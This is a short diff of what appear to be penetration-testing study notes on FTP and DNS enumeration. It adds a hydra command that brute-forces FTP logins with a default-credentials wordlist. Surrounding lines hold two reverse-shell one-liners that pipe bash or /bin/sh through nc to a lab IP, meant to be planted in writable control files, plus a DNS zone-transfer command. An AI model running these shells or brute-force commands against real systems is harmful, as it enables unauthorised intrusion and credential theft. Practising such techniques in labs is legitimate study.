@@ -33,6 +33,7 @@ ftp via anonymouse
 - -- e.g 
                       “product-control” file:       `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc 192.168.45.220 1234 > /tmp/f`
                       “web-control” file:        ` nc -e /bin/sh 192.168.45.220 1235`
+- Bruteforce for username and password `hydra -C /usr/share/seclists/Passwords/Default-Credentials/ftp-betterdefaultpasslist.txt ftp://192.168.243.183`
     
 53/port dns:
 - `dig axfr @<DNS_IP>`
